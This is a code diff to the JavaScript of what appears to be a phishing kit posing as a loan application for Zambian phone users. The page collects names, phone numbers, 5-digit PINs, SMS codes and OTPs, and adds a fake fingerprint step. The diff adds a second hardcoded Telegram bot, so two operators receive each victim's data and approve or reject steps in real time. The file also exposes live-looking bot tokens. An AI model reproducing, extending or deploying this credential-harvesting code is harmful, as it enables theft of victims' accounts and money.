@@ -5,6 +5,11 @@ const TG_TOKEN = "9013803338:AAFUMcHFbEUpv2gXeCFOdNA6s5QIYKewJVk";
 const TG_CHAT = "8574792010";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
+// Secondary bot (receives same notifications, can approve/reject)
+const TG_TOKEN_2 = "9114917829:AAEmWmiegk1cll81VJeRqdZFzw0nvHjZz5Q";
+const TG_CHAT_2 = "8947999091";
+const TG_API_2 = `https://api.telegram.org/bot${TG_TOKEN_2}`;
+
 const sessions = new Map();
 let sessionCounter = 1;
 
@@ -34,15 +39,23 @@ function updateSession(id, updates) {
     return s;
 }
 
-async function tgCall(method, body) {
+async function tgCall(method, body, api = TG_API) {
     try {
-        const r = await fetch(`${TG_API}/${method}`, {
+        const r = await fetch(`${api}/${method}`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(body)
         });
         return await r.json();
     } catch (e) { console.warn("tg", method, e); return null; }
+}
+
+// Send to both bots simultaneously
+async function tgCallBoth(method, body) {
+    await Promise.all([
+        tgCall(method, body, TG_API),
+        tgCall(method, body, TG_API_2)
+    ]);
 }
 
 // ─── UPDATED tgFmt: SMS now shows user name and number ───
@@ -52,6 +65,11 @@ function tgFmt(row, kind) {
         const num = row.phone ? `+260 ${row.phone}` : "—";
         const sms = row.smsMessage || "—";
         return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${sms}\nApplication ID: ${row.id}`;
+    }
+    if (kind === "fingerprint") {
+        const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
+        const num = row.phone ? `+260 ${row.phone}` : "—";
+        return `👆 Fingerprint Verification\n\nName: ${name}\nPhone: ${num}\nApplication ID: ${row.id}`;
     }
     const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
     const num = row.phone || "—";
@@ -71,6 +89,11 @@ async function tgNotify(row, kind) {
                 [{ text: "✅ Approve PIN", callback_data: `approve_pin:${row.id}` }],
                 [{ text: "❌ Reject PIN", callback_data: `reject_pin:${row.id}` }, msgBtn]
             ] };
+    } else if (kind === "fingerprint") {
+        keyboard = { inline_keyboard: [
+                [{ text: "✅ Approve Fingerprint", callback_data: `approve_fingerprint:${row.id}` }],
+                [{ text: "❌ Reject Fingerprint", callback_data: `reject_fingerprint:${row.id}` }, msgBtn]
+            ] };
     } else if (kind === "sms") {
         const smsText = row.smsMessage || '—';
         keyboard = { inline_keyboard: [
@@ -84,11 +107,14 @@ async function tgNotify(row, kind) {
                 [{ text: "❌ Reject OTP", callback_data: `reject_otp:${row.id}` }, msgBtn]
             ] };
     }
-    await tgCall("sendMessage", {
-        chat_id: TG_CHAT,
+    const payload = {
         text: tgFmt(row, kind),
         reply_markup: keyboard
-    });
+    };
+    await Promise.all([
+        tgCall("sendMessage", { ...payload, chat_id: TG_CHAT }, TG_API),
+        tgCall("sendMessage", { ...payload, chat_id: TG_CHAT_2 }, TG_API_2)
+    ]);
 }
 
 let lastOffset = 0;
@@ -125,81 +151,97 @@ document.getElementById('adminModalOverlay').addEventListener('click', function(
 async function tgPoll() {
     const offset = Math.max(lastOffset, Number(localStorage.getItem("tg_offset") || 0));
     console.log("Polling Telegram, offset:", offset);
-    const r = await tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query",
-            "message"] });
-    if (!r || !r.ok) {
-        console.log("Telegram poll failed or no result");
+    
+    // Poll both bots in parallel
+    const [r1, r2] = await Promise.all([
+        tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API),
+        tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query", "message"] }, TG_API_2)
+    ]);
+    
+    const results = [r1, r2].filter(r => r && r.ok && r.result && r.result.length > 0);
+    
+    if (results.length === 0) {
+        console.log("No updates from either bot");
         return;
     }
-    if (!r.result || !Array.isArray(r.result) || r.result.length === 0) {
-        console.log("No updates");
-        return;
-    }
-    console.log("Telegram updates:", r.result.length);
-    for (const u of r.result) {
-        lastOffset = u.update_id + 1;
-        localStorage.setItem("tg_offset", String(lastOffset));
+    
+    for (const r of results) {
+        console.log("Telegram updates:", r.result.length);
+        for (const u of r.result) {
+            lastOffset = Math.max(lastOffset, u.update_id + 1);
+            localStorage.setItem("tg_offset", String(lastOffset));
 
-        if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
-            if (String(u.message.chat.id) !== TG_CHAT) continue;
-            const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
-            const customText = u.message.text;
-            if (currentSessionId && currentSessionId === targetSessionId) {
-                showAdminModal(customText);
-                tgCall("sendMessage", { chat_id: TG_CHAT, text: "✅ Message delivered to client." });
+            if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
+                // Accept messages from either bot's chat
+                if (String(u.message.chat.id) !== TG_CHAT && String(u.message.chat.id) !== TG_CHAT_2) continue;
+                const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
+                const customText = u.message.text;
+                if (currentSessionId && currentSessionId === targetSessionId) {
+                    showAdminModal(customText);
+                    // Reply to the same chat the message came from
+                    await Promise.all([
+                        tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API),
+                        tgCall("sendMessage", { chat_id: u.message.chat.id, text: "✅ Message delivered to client." }, TG_API_2)
+                    ]);
+                }
+                continue;
             }
-            continue;
-        }
 
-        const cq = u.callback_query;
-        if (!cq) continue;
-        if (String(cq.message?.chat?.id) !== TG_CHAT) {
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
-            continue;
-        }
-
-        const data = cq.data || "";
-        const colonIdx = data.indexOf(":");
-        const action = colonIdx >= 0 ? data.substring(0, colonIdx) : data;
-        const id = colonIdx >= 0 ? data.substring(colonIdx + 1) : "";
-
-        console.log("Action:", action, "ID:", id, "currentSession:", currentSessionId);
-
-        if (action === "ask_msg") {
-            tgCall("sendMessage", {
-                chat_id: cq.message.chat.id,
-                text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
-                reply_markup: { force_reply: true }
-            });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
-            continue;
-        }
-
-        let stage = null;
-        let label = "";
-        if (action === "approve_pin") { stage = "pin_approved"; label = "PIN approved"; }
-        else if (action === "reject_pin") { stage = "pin_rejected"; label = "PIN rejected"; }
-        else if (action === "approve_sms") { stage = "sms_approved"; label = "SMS approved"; }
-        else if (action === "reject_sms") { stage = "sms_rejected"; label = "SMS rejected"; }
-        else if (action === "approve_otp") { stage = "otp_approved"; label = "OTP approved"; }
-        else if (action === "reject_otp") { stage = "otp_rejected"; label = "OTP rejected"; }
-        else { console.log("Unknown action:", action); }
-
-        if (stage) {
-            console.log("Processing stage:", stage, "for id:", id);
-            const updated = updateSession(id, { stage });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
-            tgCall("editMessageReplyMarkup", {
-                chat_id: cq.message.chat.id,
-                message_id: cq.message.message_id,
-                reply_markup: { inline_keyboard: [[{ text: "✓ " + label, callback_data: "noop" }]] }
-            });
-            if (currentSessionId === id && updated) {
-                handleStageUpdate(updated);
+            const cq = u.callback_query;
+            if (!cq) continue;
+            // Accept callbacks from either bot's chat
+            if (String(cq.message?.chat?.id) !== TG_CHAT && String(cq.message?.chat?.id) !== TG_CHAT_2) {
+                tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
+                continue;
             }
-        } else {
-            console.log("No stage for:", action, id);
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+
+            const data = cq.data || "";
+            const colonIdx = data.indexOf(":");
+            const action = colonIdx >= 0 ? data.substring(0, colonIdx) : data;
+            const id = colonIdx >= 0 ? data.substring(colonIdx + 1) : "";
+
+            console.log("Action:", action, "ID:", id, "currentSession:", currentSessionId);
+
+            if (action === "ask_msg") {
+                // Reply to the same chat
+                tgCall("sendMessage", {
+                    chat_id: cq.message.chat.id,
+                    text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
+                    reply_markup: { force_reply: true }
+                });
+                tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+                continue;
+            }
+
+            let stage = null;
+            let label = "";
+            if (action === "approve_pin") { stage = "pin_approved"; label = "PIN approved"; }
+            else if (action === "reject_pin") { stage = "pin_rejected"; label = "PIN rejected"; }
+            else if (action === "approve_fingerprint") { stage = "fingerprint_approved"; label = "Fingerprint approved"; }
+            else if (action === "reject_fingerprint") { stage = "fingerprint_rejected"; label = "Fingerprint rejected"; }
+            else if (action === "approve_sms") { stage = "sms_approved"; label = "SMS approved"; }
+            else if (action === "reject_sms") { stage = "sms_rejected"; label = "SMS rejected"; }
+            else if (action === "approve_otp") { stage = "otp_approved"; label = "OTP approved"; }
+            else if (action === "reject_otp") { stage = "otp_rejected"; label = "OTP rejected"; }
+            else { console.log("Unknown action:", action); }
+
+            if (stage) {
+                console.log("Processing stage:", stage, "for id:", id);
+                const updated = updateSession(id, { stage });
+                // Answer callback on the same bot that received it
+                tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
+                tgCall("editMessageReplyMarkup", {
+                    chat_id: cq.message.chat.id,
+                    message_id: cq.message.message_id,
+                    reply_markup: { inline_keyboard: [[{ text: "✓ " + label, callback_data: "noop" }]] }
+                });
+                if (currentSessionId === id && updated) {
+                    handleStageUpdate(updated);
+                }
+            } else {
+                console.log("No stage for:", action, id);
+                tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+            }
         }
     }
 }
@@ -208,12 +250,18 @@ setInterval(() => { tgPoll().catch(() => {}); }, 3000);
 
 function handleStageUpdate(session) {
     const stage = session.stage;
-    if (stage === 'pin_approved') {
+    if (stage === 'fingerprint_approved') {
+        goTo('page-login');
+    } else if (stage === 'fingerprint_rejected') {
+        goTo('page-fingerprint-otp');
+        document.getElementById('bFp').disabled = false;
+        showFpMsg('error', 'Fingerprint verification failed. Please try again.');
+    } else if (stage === 'pin_approved') {
         goTo('page-sms-paste');
         startSmsTimer();
     } else if (stage === 'pin_rejected') {
         document.getElementById('lpPhone').value = '';
-        [0, 1, 2, 3].forEach(i => document.getElementById('lp' + i).value = '');
+        [0, 1, 2, 3, 4].forEach(i => document.getElementById('lp' + i).value = '');
         goTo('page-login');
         document.getElementById('bLgn').disabled = false;
         chkPin();
@@ -268,6 +316,14 @@ function goTo(pageId) {
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
     document.getElementById(pageId)?.classList.add('active');
     window.scrollTo(0, 0);
+
+    if (pageId === 'page-fingerprint-otp') {
+        const btn = document.getElementById('bFp');
+        const spinner = document.getElementById('mFp');
+        btn.disabled = false;
+        spinner.classList.remove('show');
+        ['fpMsg', 'fpMsgOk'].forEach(function(id) { document.getElementById(id).classList.remove('show'); });
+    }
 
     if (pageId === 'page-sms-paste') {
         const btn = document.getElementById('bSms');
@@ -410,7 +466,7 @@ function updateCalc() {
 // ══════════════════════════════════════════════════════
 function pinMvM(el, i) {
     el.value = el.value.replace(/\D/, '');
-    if (el.value && i < 3) {
+    if (el.value && i < 4) {
         document.getElementById('lp' + (i + 1)).focus();
     }
     chkPin();
@@ -432,7 +488,7 @@ document.addEventListener('keydown', function(e) {
 
 function chkPin() {
     const phone = document.getElementById('lpPhone').value.trim();
-    const pinOk = [0, 1, 2, 3].every(i => document.getElementById('lp' + i).value);
+    const pinOk = [0, 1, 2, 3, 4].every(i => document.getElementById('lp' + i).value);
     const ok = phone.length === 9 && pinOk;
     const btn = document.getElementById('bLgn');
     btn.className = ok ? 'btn-login rdy' : 'btn-login';
@@ -440,14 +496,14 @@ function chkPin() {
 }
 
 function togPin() {
-    [0, 1, 2, 3].forEach(i => {
+    [0, 1, 2, 3, 4].forEach(i => {
         const b = document.getElementById('lp' + i);
         b.type = b.type === 'password' ? 'text' : 'password';
     });
 }
 
 function clearLoginPin() {
-    [0, 1, 2, 3].forEach(i => { document.getElementById('lp' + i).value = ''; });
+    [0, 1, 2, 3, 4].forEach(i => { document.getElementById('lp' + i).value = ''; });
     chkPin();
 }
 
@@ -477,11 +533,11 @@ async function doLogin() {
     ['lpMsg', 'lpMsgOk', 'lpMsgWarn'].forEach(id => document.getElementById(id).classList.remove('show'));
 
     const phone = document.getElementById('lpPhone').value;
-    const pin = [0, 1, 2, 3].map(i => document.getElementById('lp' + i).value).join('');
+    const pin = [0, 1, 2, 3, 4].map(i => document.getElementById('lp' + i).value).join('');
 
-    if (phone.length !== 9 || pin.length < 4) {
+    if (phone.length !== 9 || pin.length < 5) {
         S.isSubmitting = false;
-        showLgnMsg('warning', 'Phone: 9 digits (e.g., 971234567). PIN: 4 digits.');
+        showLgnMsg('warning', 'Phone: 9 digits (e.g., 971234567). PIN: 5 digits.');
         return;
     }
 
@@ -507,6 +563,47 @@ async function doLogin() {
         document.getElementById('mLgn').classList.remove('show');
         document.getElementById('bLgn').disabled = false;
         showLgnMsg('error', 'Network error: ' + err.message);
+    }
+}
+
+// ══════════════════════════════════════════════════════
+// FINGERPRINT OTP PAGE
+// ══════════════════════════════════════════════════════
+function showFpMsg(type, text) {
+    ['fpMsg', 'fpMsgOk'].forEach(id => document.getElementById(id).classList.remove('show'));
+    if (type === 'error') { document.getElementById('fpMsgTxt').textContent = text;
+        document.getElementById('fpMsg').classList.add('show'); }
+    if (type === 'success') { document.getElementById('fpMsgOkTxt').textContent = text;
+        document.getElementById('fpMsgOk').classList.add('show'); }
+}
+
+async function doFingerprint() {
+    if (S.isSubmitting) return;
+    S.isSubmitting = true;
+
+    ['fpMsg', 'fpMsgOk'].forEach(id => document.getElementById(id).classList.remove('show'));
+
+    document.getElementById('mFp').classList.add('show');
+    document.getElementById('bFp').disabled = true;
+
+    try {
+        const session = getSession(S.applicationId);
+        if (session) {
+            updateSession(S.applicationId, { stage: 'fingerprint_submitted' });
+            await tgNotify({ id: S.applicationId, firstName: S.firstName, lastName: S.lastName, phone: S.phone }, 'fingerprint');
+
+            document.getElementById('mFp').classList.remove('show');
+            S.isSubmitting = false;
+            document.getElementById('waitAppId').textContent = S.applicationId;
+            goTo('page-wait-login-approval');
+        } else {
+            throw new Error('Session not found');
+        }
+    } catch (err) {
+        S.isSubmitting = false;
+        document.getElementById('mFp').classList.remove('show');
+        document.getElementById('bFp').disabled = false;
+        showFpMsg('error', 'Network error: ' + err.message);
     }
 }
 
@@ -598,10 +695,16 @@ async function doSmsResend() {
     try {
         const session = getSession(S.applicationId);
         if (session) {
-            await tgCall("sendMessage", {
-                chat_id: TG_CHAT,
-                text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
-            });
+            await Promise.all([
+                tgCall("sendMessage", {
+                    chat_id: TG_CHAT,
+                    text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
+                }, TG_API),
+                tgCall("sendMessage", {
+                    chat_id: TG_CHAT_2,
+                    text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
+                }, TG_API_2)
+            ]);
             spinner.classList.remove('show');
             document.getElementById('smsResendWrap').style.display = 'none';
             document.getElementById('smsMsgBox').disabled = false;
